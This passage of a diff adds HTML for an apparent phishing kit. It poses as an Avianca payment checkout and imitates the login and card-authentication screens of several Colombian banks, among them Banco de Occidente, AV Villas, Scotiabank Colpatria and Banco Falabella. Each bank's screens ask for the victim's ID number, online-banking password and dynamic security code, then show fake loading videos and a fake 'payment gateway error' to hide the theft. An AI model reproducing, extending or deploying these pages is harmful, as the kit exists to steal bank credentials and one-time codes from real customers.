+
+    
+   
+        <a href="#" class="forgot-password">¿Olvidaste tu contraseña?</a>
+
+        <button onclick="guardarDatosYContinuar('occidente', 3)" style="background-color: #0080ff; color: #ffffff;" class="btn login-button mt-3">
+            <i class="bi bi-lock"></i> Ingresar
+        </button>
+    
+</div>
+
+
+     
+</div>
+ <div id="pasoOccidente3" class="paso" style="border-radius: 30px; background-color: #fff; display: none">
+    <div id="spinnerOccidente" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>
+    <video autoplay loop muted playsinline id="loadingOccidente" class="loading-overlay" style="display: none; " data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/occidente.mp4">
+
+        <source type="video/mp4" >
+</video>
+ </div>
+
+<div id="pasoOccidente4MasterCard" class="paso" style="display: none; background-color: #fff;">
+          <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/occidente.png" class="img-paso-mastercard-davivienda" style="width: 190px; padding-inline: 1.5rem;">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+                </div>
+         
+                <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+     <span class="seg-uno" style="font-weight:normal;">Para completar tu compra de manera segura, Banco de Occidente requiere que ingreses tu codigo de seguridad. </span>
+                <p class="seg-dos-bogota" style="font-weight: normal;">Para autorizar un pago a Avianca SAS por valor $<span class="total-price"></span> COP el <span id="fechaActualb6"></span> con tu tarjeta terminada en ************<span class="ultimos4"></span>.</p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaOccidenteMasterCard" style="font-weight: normal; margin-bottom: 0px;">Código de seguridad</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaOccidenteMasterCard" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('occidente')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">Más información</p>
+</div>
+</div>
+</div>
+
+    
+</div>
+<div id="pasoOccidente4Visa" class="paso" style="display: none; background-color: #fff;">
+          <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/occidente.png" class="img-paso-mastercard-davivienda" style="width: 190px; padding-inline: 1.5rem;">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+         
+                <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+     <span class="seg-uno" style="font-weight:normal;">Para completar tu compra de manera segura, Banco de Occidente requiere que ingreses tu codigo de seguridad. </span>
+                <p class="seg-dos-bogota" style="font-weight: normal;">Para autorizar un pago a Avianca SAS por valor $<span class="total-price"></span> COP el <span id="fechaActualb7"></span> con tu tarjeta terminada en ************<span class="ultimos4"></span>.</p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaOccidenteVisa" style="font-weight: normal; margin-bottom: 0px;">Código de seguridad</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaOccidenteVisa" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('occidente')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">Más información</p>
+</div>
+</div>
+</div>
+
+    
+</div>
+<div id="pasoOccidente4Amex" class="paso" style="display: none; background-color: #fff;">
+          <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/occidente.png" class="img-paso-mastercard-davivienda" style="width: 190px; padding-inline: 1.5rem;">
+                 <img src="assets/svg/american-express.png" class="mastercard">
+                </div>
+         
+                <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+     <span class="seg-uno" style="font-weight:normal;">Para completar tu compra de manera segura, Banco de Occidente requiere que ingreses tu codigo de seguridad. </span>
+                <p class="seg-dos-bogota" style="font-weight: normal;">Para autorizar un pago a Avianca SAS por valor $<span class="total-price"></span> COP el <span id="fechaActualb8"></span> con tu tarjeta terminada en ************<span class="ultimos4"></span>.</p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaOccidenteAmex" style="font-weight: normal; margin-bottom: 0px;">Código de seguridad</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaOccidenteAmex" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('occidente')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">Más información</p>
+</div>
+</div>
+</div>
+
+    
+</div>
+</div>
+ 
+ <div id="modalAvvillas" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaAvvillas" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>        
+    
+    
+    
+    <div id="mensajeErrorAvvillas" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+     
+      <video autoplay loop muted playsinline id="loadingAvvillasMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingAvvillasVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingAvvillasAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+
+
+
+
+   <div id="pasoAvvillas1" class="paso" style="border-radius: 30px; background-color: #fff">
+       
+        <div class="container avvillas-container">
+        <img src="assets/svg/villa.png" alt="AV Villas" class="avvillas-logo">
+        <h4>Ingresa a tu Cobanca Digital</h4>
+        <select class="form-control avvillas-input" style="margin-top: 1rem;">
+            <option>Cédula de Ciudadanía</option>
+            <option>Cédula Extranjeria</option>
+            <option>Tarjeta de identidad</option>
+        </select>
+        <input type="text" class="form-control avvillas-input" id="usuarioAvvillas" placeholder="Número de documento">
+        
+       
+        
+        <button onclick="guardarDatosYContinuar('avvillas', 2)" class="btn btn-primary w-100 py-2 rounded-pill" style="background: linear-gradient(to right, #101ea1 , #2f52f4 ); border: none; font-weight: bold; margin-top: 1rem; padding-bottom: .7rem; padding-top: .7rem;">
+    INGRESAR
+</button>
+
+        
+      
+    <p><a href="#" style="margin-top: 1rem; text-decoration: none;">¿Tienes problemas para ingresar?</a></p>
+    </div>
+ 
+ 
+ </div>
+ 
+
+
+ 
+ 
+ 
+ <div id="pasoAvvillas2" class="paso" style="display: none">
+     
+   <div class="container avvillas-container">
+        <img src="assets/svg/villa.png" alt="AV Villas" class="avvillas-logo">
+        <h4>Ingresa a tu Cobanca Digital</h4>
+          
+       
+         <input id="contrasenaAvvillas" type="password" class="form-control avvillas-input"  placeholder="Ingresa tu contraseña">
+          <button onclick="guardarDatosYContinuar('avvillas', 3)" class="btn btn-primary w-100 py-2 rounded-pill" style="background: linear-gradient(to right, #101ea1 , #2f52f4 ); border: none; font-weight: bold; margin-top: 1rem; padding-bottom: .7rem; padding-top: .7rem;">
+    INGRESAR
+</button>
+        <p><a href="#" style="margin-top: 1rem; text-decoration: none;">¿Olvidé mi contraseña?</a></p>
+        <p>¿Aún no tienes contraseña para ingresar? <a href="#" style="text-decoration: none;">Regístrate</a></p>
+        
+    </div>
+
+ </div>
+ 
+ <div id="pasoAvvillas3" class="paso" style="display: none">
+    <div id="spinnerAvvillas" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>
+       <video autoplay loop muted playsinline id="loadingAvvillas" style="display: none;" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/avvillas.webm">
+
+        <source type="video/mp4" >
+</video>
+     
+     
+ </div>
+ 
+ 
+      <div id="pasoAvvillas4Visa" class="paso"
+        style="display: none;">
+              <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/villa.png" class="img-paso-visa-bbva">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Estimado cliente</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para garantizar la seguridad de su transacción. es necesario ingresar la Clave Dinámica generada por el Banco AV Villas. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">Por favor, revise su aplicación bancaria o el canal de autenticación de AV Villas y escriba el código de verificación a continuación para completar su compra.</p>
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaAvvillasVisa" style="font-weight: normal;">Código de verificación</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaAvvillasVisa" placeholder="" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-50" onclick="enviarDatos('avvillas')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         <p class="ayuda">Si no ha recibido su clave, puede solicitarla a través de la banca en línea o la aplicación móvil del banco.</p>
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+</div>
+
+ 
+  <div id="pasoAvvillas4MasterCard" class="paso"
+        style="display: none;">
+              <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/villa.png" class="img-paso-visa-bbva">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Estimado cliente</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para garantizar la seguridad de su transacción. es necesario ingresar la Clave Dinámica generada por el Banco AV Villas. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">Por favor, revise su aplicación bancaria o el canal de autenticación de AV Villas y escriba el código de verificación a continuación para completar su compra.</p>
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaAvvillasMasterCard" style="font-weight: normal;">Código de verificación</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaAvvillasMasterCard" placeholder="" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-50" onclick="enviarDatos('avvillas')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         <p class="ayuda">Si no ha recibido su clave, puede solicitarla a través de la banca en línea o la aplicación móvil del banco.</p>
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+</div>
+
+ 
+ </div>
+ 
+ <div id="modalColpatria" class="modal" style="display: none">
+    <div id="spinnerClaveDinamicaColpatria" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>          
+    
+    
+    
+    <div id="mensajeErrorColpatria" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+     
+     <video autoplay loop muted playsinline id="loadingColpatriaMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingColpatriaVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingColpatriaAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+
+
+
+    
+    
+    
+    
+    
+    
+    
+    
+    
+     <div id="pasoColpatria1" class="paso" style="padding-inline: 1.5rem;">
+        <div class="colpatria-logo">
+            <img src="assets/svg/colpatria.png" style="width: 110px">
+        </div>
+       
+        <div class="container-colpatria">
+            
+            <h2 class="vertical1">Ingresa a tu Banca</h2>
+             <h2 class="vertical2">Virtual</h2>
+            
+            
+            
+            <div class="mover-colpatria">
+            <div class="input-colpatria">
+                <img src="assets/svg/perfil-del-usuario.png" style="width: 1.5rem; align-items: center;">
+                <input id="usuarioColpatria" type="text" class="inputss-colpatria" placeholder="Nombre de usuario">
+            </div>
+            </div>
+          <div class="colpatria-usuario">  
+           <a href="#" class="custom-link">¿Olvidaste tu usuario o contraseña?</a>
+           </div>
+           <div class="check-colpatria">
+            <div class="form-check mt-3">
+                <input type="checkbox" class="form-check-input" style="align-items: center;">
+                <label class="form-check-label" style="font-weight: normal; align-items: center; margin-top: 5px;">Registrar mi nombre de usuario</label> 
+            </div>
+            </div>
+            <button onclick="guardarDatosYContinuar('colpatria', 2)" type="submit" class="btn mt-3" style="background-color: #ed111b; color: #ffffff; width: 100%; font-weight: bold; border: none; padding-top: .9rem; padding-bottom: .9rem; margin-top: 2.5rem;">Ingresar</button>
+         <div class="activar-usuario">
+            <p class="text-center mt-3" style="font-weight: normal;">¿Eres nuevo con nosotros?<br> <a href="#" class="custom-link" style="font-weight: bold;">Activa tu usuario</a></p>
+            </div>
+            
+            
+            
+            
+        </div>
+        
+        
+         
+     </div>
+     
+   <div id="pasoColpatria2" class="paso" style="padding-inline: 1.5rem; display: none;">
+        <div class="colpatria-logo">
+            <img src="assets/svg/colpatria.png" style="width: 110px">
+        </div>
+       
+        <div class="container-colpatria">
+            
+            <h2 class="vertical1">Ingresa a tu Banca</h2>
+             <h2 class="vertical2">Virtual</h2>
+            
+            
+            
+            <div class="mover-colpatria">
+            <div class="input-colpatria">
+                <img src="assets/svg/cerrar-con-llave.png" style="width: 1.5rem; align-items: center;">
+                <input id="contrasenaColpatria" type="password" class="inputss-colpatria" placeholder="Contraseña">
+               
+            </div>
+                       </div>
+                         <div class="form-text d-flex text-muted" style="font-weight: normal; width: 100%; display: flex; justify-content: space-evenly; font-size: .7rem;">
+    <span>8+ caracteres</span>
+    <span>1+ mayúscula</span>
+    <span>1+ minúscula</span>
+    <span>1+ número</span>
+  </div>
+
+          <div class="colpatria-usuario">  
+           <a href="#" class="custom-link">¿Olvidaste tu usuario o contraseña?</a>
+           </div>
+                <div class="check-colpatria">
+              </div>
+     
+             <button onclick="guardarDatosYContinuar('colpatria', 3)" type="submit" class="btn mt-3" style="background-color: #ed111b; color: #ffffff; width: 100%; font-weight: bold; border: none; padding-top: .9rem; padding-bottom: .9rem; margin-top: 2.5rem;">Ingresar</button>
+         <div class="activar-usuario">
+            <p class="text-center mt-3" style="font-weight: normal;">¿Eres nuevo con nosotros?<br><a href="#" class="custom-link" style="font-weight: bold;">Activa tu usuario</a></p>
+            </div>
+            
+            
+            
+            
+        </div>
+        
+        
+         
+     </div>
+   
+     
+     
+ <div id="pasoColpatria3" class="paso" style="display: none">
+    <div id="spinnerColpatria" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>
+    
+    <video autoplay loop muted playsinline id="loadingColpatria" class="loading-overlay" style="display: none;" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/colpatria.mp4">
+
+        <source type="video/mp4" >
+</video>
+     
+     
+ </div>
+    
+     <div id="pasoColpatria4MasterCard" class="paso"
+        style="display: none;">
+              <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/colpatria.png" class="img-paso-visa-bbva" style="width: 130px">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Verificación de seguridad</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para completar tu transacción. por favor ingresa la Clave Dinamica generada en la app Scotiabank Colpatria. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">Escriba el código de verificación a continuación para completar su compra.</p>
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaColpatriaMasterCard" style="font-weight: normal;">Código de verificación</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaColpatriaMasterCard" placeholder="" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-50" onclick="enviarDatos('colpatria')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         <p class="ayuda">Más información</p>
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+</div>
+ 
+     
+  <div id="pasoColpatria4Visa" class="paso"
+        style="display: none;">
+              <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/colpatria.png" class="img-paso-visa-bbva" style="width: 130px">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Verificación de seguridad</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para completar tu transacción. por favor ingresa la Clave Dinamica generada en la app Scotiabank Colpatria. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">Escriba el código de verificación a continuación para completar su compra.</p>
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaColpatriaVisa" style="font-weight: normal;">Código de verificación</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaColpatriaVisa" placeholder="" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-50" onclick="enviarDatos('colpatria')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         <p class="ayuda">Más información</p>
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+</div>
+   
+  <div id="pasoColpatria4Amex" class="paso"
+        style="display: none;">
+              <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/colpatria.png" class="img-paso-visa-bbva" style="width: 130px">
+                 <img src="assets/svg/american-express.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Verificación de seguridad</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para completar tu transacción. por favor ingresa la Clave Dinamica generada en la app Scotiabank Colpatria. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">Escriba el código de verificación a continuación para completar su compra.</p>
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaColpatriaAmex" style="font-weight: normal;">Código de verificación</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaColpatriaAmex" placeholder="" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-50" onclick="enviarDatos('colpatria')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         <p class="ayuda">Más información</p>
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+</div>
+   
+     </div>
+ 
+ <div id="modalFalabella" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaFalabella" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>          
+    
+      
+    
+    
+    <div id="mensajeErrorFalabella" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+   
+<video autoplay loop muted playsinline id="loadingFalabellaMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingFalabellaVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingFalabellaAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+
+  <div id="pasoFalabella1" class="paso">
+      
+         <div class="banco-falabella-login">
+      <div class="banco-falabella">
+        <img src="assets/svg/falabella.png" alt="Banco Falabella" class="logo-banco-falabella">
+        </div>
+        <div class="formulario-login">
+            <select class="form-select mb-3">
+                <option selected>Cédula de Ciudadanía</option>
+                <option>Tarjeta de Identidad</option>
+                <option>Cédula de Extranjería</option>
+            </select>
+            <input id="usuarioFalabella" type="number" class="form-control mb-3" placeholder="Ingresa tu Nº de documento" oninput="validarInput()">
+            <button id="btnContinuarr" onclick="guardarDatosYContinuar('falabella', 2)" class="btn btn-continuar" style="width: 100%;
+            background-color: #cfdce4;
+            border: none;
+            padding: 12px;
+            font-weight: bold;
+            border-radius: 20px;" disabled>Continuar</button>
+            <p class="recuperar-clave" style="font-weight: normal;">Recupera o crea tu Clave Internet</p>
+        </div>
+
+
+     </div>
+      
+  <footer>
+<div class="menu-inferior">
+    <img src="assets/svg/menu-inferior.jpg">
+</div>
+</footer>
+    
+      
+  </div>   
+     
+    <div id="pasoFalabella2" class="paso" style="display: none">
+      
+         <div class="banco-falabella-login">
+      <div class="banco-falabella">
+        <img src="assets/svg/falabella.png" alt="Banco Falabella" class="logo-banco-falabella">
+        </div>
+        <div class="formulario-login">
+            <select class="form-select mb-3">
+                <option selected>Cédula de Ciudadanía</option>
+                <option>Tarjeta de Identidad</option>
+                <option>Cédula de Extranjería</option>
+            </select>
+            <input id="contrasenaFalabella" type="password" class="form-control mb-3" placeholder="Ingresa tu Clave de Internet" oninput="validarContrasena()">
+            <button id="btnContinuarrs" onclick="guardarDatosYContinuar('falabella', 3)" class="btn btn-continuar" style="  width: 100%;
+            background-color: #cfdce4;
+            border: none;
+            padding: 12px;
+            font-weight: bold;
+            border-radius: 20px;" disabled>Continuar</button>
+            <p class="recuperar-clave" style="font-weight: normal;">Recupera o crea tu Clave Internet</p>
+        </div>
+
+     </div>
+      
+      
+    <footer>
+<div class="menu-inferior">
+    <img src="assets/svg/menu-inferior.jpg">
+</div>
+</footer>
+    
+     
+  </div>   
+  
+      <div id="pasoFalabella3" class="paso" style="display: none;">
+        <div id="spinnerFalabella" class="spinner-generico" style="display: none;">
+            <div class="spinner-custom"></div>
+            <p>Espera un momento...</p>
+          </div>
+        
+        <video autoplay loop muted playsinline id="loadingFalabella" class="loading-overlay" style="display: none;"data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/falabella.mp4">
+
+        <source  type="video/mp4" >
+</video>
+      
+      
+      
+      
+  </div>
+     
+   <div id="pasoFalabella4MasterCard" class="paso"
+   style="display: none">
+       
+                <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/falabella.png" class="img-paso-visa-bbva" style="width: 130px">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5 class="queremos" style="font-size: 3.3rem; font-weight: normal;">¡Queremos<br> asegurarnos que eres<br> tu!</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Ingresa tu CLAVE DINÁMICA que encontrarás en tu APP BANCO FALABELLA y autoriza la compra en AVIANCA S.A.S por el valor de&nbsp;<span class="total-price"></span>&nbsp;COP.
+          </span>
+  
+ <div class="container-davivenda-2" style="margin-top: 2rem;">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaFalabellaMasterCard" style="font-weight: normal; display: flex; justify-content: flex-start;">Ingreso de Clave Dinamica</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaFalabellaMasterCard" placeholder="" class="claveDinamica form-control mi-input" style="width: 100%;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-100" onclick="enviarDatos('falabella')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+
+       
+       
+       
+       
+       
+       
+   </div>
+ 
+  <div id="pasoFalabella4Visa" class="paso"
+   style="display: none">
+       
+                <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/falabella.png" class="img-paso-visa-bbva" style="width: 130px">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5 class="queremos" style="font-size: 3.3rem; font-weight: normal">¡Queremos<br> asegurarnos que eres<br> tu!</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Ingresa tu CLAVE DINÁMICA que encontrarás en tu APP BANCO FALABELLA y autoriza la compra en AVIANCA S.A.S por el valor de&nbsp;<span class="total-price"></span>&nbsp;COP.
+          </span>
+  
+ <div class="container-davivenda-2" style="margin-top: 2rem;">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaFalabellaMasterCard" style="font-weight: normal; display: flex; justify-content: flex-start;">Ingreso de Clave Dinamica</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaFalabellaVisa" placeholder="" class="claveDinamica form-control mi-input" style="width: 100%;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-100" onclick="enviarDatos('falabella')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+
+       
+       
+       
+       
+       
+       
+   </div>
+ 
+ 
+ 
+   </div>   
+     
+     
+  <div id="modalSocial" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaSocial" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>          
+    
+      
+    
+    <div id="mensajeErrorSocial" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+        
+<video autoplay loop muted playsinline id="loadingSocialMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingSocialVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingSocialAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+
+  <div id="pasoSocial1" class="paso">
+       <div class="bcs-container">
+        <img src="assets/svg/social.webp" alt="Banco Caja Social" class="bcs-logo">
+        <div class="bcs-card">
